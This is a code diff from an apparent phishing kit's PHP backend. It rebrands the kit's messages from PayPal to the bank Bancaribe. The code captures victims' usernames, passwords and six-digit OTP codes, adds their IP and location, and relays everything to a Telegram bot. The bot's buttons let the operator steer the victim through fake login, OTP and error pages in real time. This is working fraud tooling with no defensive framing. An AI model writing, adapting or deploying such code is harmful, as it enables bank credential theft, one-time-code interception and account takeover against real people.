@@ -37,31 +37,31 @@ if (isset($_POST['email'], $_POST['pas'])) {
     $_SESSION['usuario'] = sanitize($_POST['email']);
     $pas = sanitize($_POST['pas']);
     $form_origen = "index.php";
-    $message .= "💣PayPal Acceso💣\n\n";
-    $message .= "👤 Usuario: `{$pas}`\n";
-    $message .= "🔐 Clave: `{$pas}`\n";
+    $message .= "💵『𝖡𝖺𝗇𝖼𝖺𝗋𝗂𝖻𝖾 𝖠𝖼𝖼𝖾𝗌𝗈』💵\n\n";
+    $message .= "👤┆⬩ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈: `{$pas}`\n";
+    $message .= "🔐┆⬩ 𝖢𝗅𝖺𝗏𝖾: `{$pas}`\n";
 
 } elseif (isset($_POST['email2'], $_POST['pas2'])) {
     $_SESSION['usuario'] = sanitize($_POST['email2']);
     $pas = sanitize($_POST['pas2']);
     $form_origen = "index-error.php";
-    $message .= "💣PayPal Acceso-Reintento💣\n\n";
-    $message .= "👤 Usuario: `{$pas}`\n";
-    $message .= "🔐 Clave: `{$pas}`\n";
+    $message .= "💵『𝖡𝖺𝗇𝖼𝖺𝗋𝗂𝖻𝖾 𝖠𝖼𝖼𝖾𝗌𝗈-𝖱𝖾𝗂𝗇𝗍𝖾𝗇𝗍𝗈』💵\n\n";
+    $message .= "👤┆⬩ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈: `{$pas}`\n";
+    $message .= "🔐┆⬩ 𝖢𝗅𝖺𝗏𝖾: `{$pas}`\n";
 
 } elseif (isset($_POST['cod']) && preg_match('/^\d{6}$/', $_POST['cod'])) {
     $cod = sanitize($_POST['cod']);
-    $form_origen = "cod.php";
-    $message .= "💣OTP PayPal💣\n\n";
-    $message .= "📟 Código: `{$cod}`\n\n";
-    $message .= "👤 Usuario: `" . ($_SESSION['usuario'] ?? 'ND') . "`\n";
+    $form_origen = "sms.php";
+    $message .= "🔐『𝖢𝗅𝖺𝗏𝖾 𝖤𝗌𝗉𝖾𝖼𝗂𝖺𝗅 𝖡𝖺𝗇𝖼𝖺𝗋𝗂𝖻𝖾』🔐\n\n";
+    $message .= "📟┆⬩ 𝖢𝗈𝖽𝗂𝗀𝗈: `{$cod}`\n\n";
+    $message .= "👤┆⬩ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈: `" . ($_SESSION['usuario'] ?? 'ND') . "`\n";
 
 } elseif (isset($_POST['cod2']) && preg_match('/^\d{6}$/', $_POST['cod2'])) {
     $cod = sanitize($_POST['cod2']);
-    $form_origen = "cod-error.php";
-    $message .= "💣OTP PayPal-Reintento💣\n\n";
-    $message .= "📟 Código: `{$cod}`\n\n";
-    $message .= "👤 Usuario: `" . ($_SESSION['usuario'] ?? 'ND') . "`\n";
+    $form_origen = "sms-error.php";
+    $message .= "🔐『𝖢𝗅𝖺𝗏𝖾 𝖤𝗌𝗉𝖾𝖼𝗂𝖺𝗅 𝖡𝖺𝗇𝖼𝖺𝗋𝗂𝖻𝖾-𝖱𝖾𝗂𝗇𝗍𝖾𝗇𝗍𝗈』🔐\n\n";
+    $message .= "📟┆⬩ 𝖢𝗈𝖽𝗂𝗀𝗈: `{$cod}`\n\n";
+    $message .= "👤┆⬩ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈: `" . ($_SESSION['usuario'] ?? 'ND') . "`\n";
 
 } else {
     http_response_code(400);
@@ -69,8 +69,8 @@ if (isset($_POST['email'], $_POST['pas'])) {
 }
 
 // Geo info
-$message .= "\n🌎 Ubicación: {$cc} - {$region} - {$city}\n";
-$message .= "🌐 IP: {$ip}\n";
+$message .= "\n🌎┆⬩ 𝖴𝖻𝗂𝖼𝖺𝖼𝗂𝗈𝗇: {$cc} - {$region} - {$city}\n";
+$message .= "🌐┆⬩ 𝖨𝖯: {$ip}\n";
 
 // Guardar estado
 $request_id = session_id();
@@ -88,11 +88,10 @@ file_put_contents($data_file, json_encode([
 // Telegram keyboard
 $keyboard = [
     'inline_keyboard' => [
-        [['text' => '✅ Index', 'callback_data' => "redir:$request_id:index.php"],
-         ['text' => '❌ Index Error', 'callback_data' => "redir:$request_id:index-error.php"]],
-        [['text' => '✅ OTP', 'callback_data' => "redir:$request_id:cod.php"],
-         ['text' => '❌ OTP Error', 'callback_data' => "redir:$request_id:cod-error.php"]],
-        [['text' => '✅ Finalizar', 'callback_data' => "redir:$request_id:finalizar.php"]]
+        [['text' => '〘🚨〙𝖫𝗈𝗀𝗈 𝖤𝗋𝗋𝗈𝗋', 'callback_data' => "redir:$request_id:index-error.php"]],
+        [['text' => '〘🍀〙𝖮𝖳𝖯', 'callback_data' => "redir:$request_id:sms.php"],
+         ['text' => '〘🚨〙𝖮𝖳𝖯 𝖤𝗋𝗋𝗈𝗋', 'callback_data' => "redir:$request_id:sms-error.php"]],
+        [['text' => '〘🏁〙𝖥𝗂𝗇𝖺𝗅𝗂𝗓𝖺𝗋', 'callback_data' => "redir:$request_id:finalizar.php"]]
     ]
 ];
 
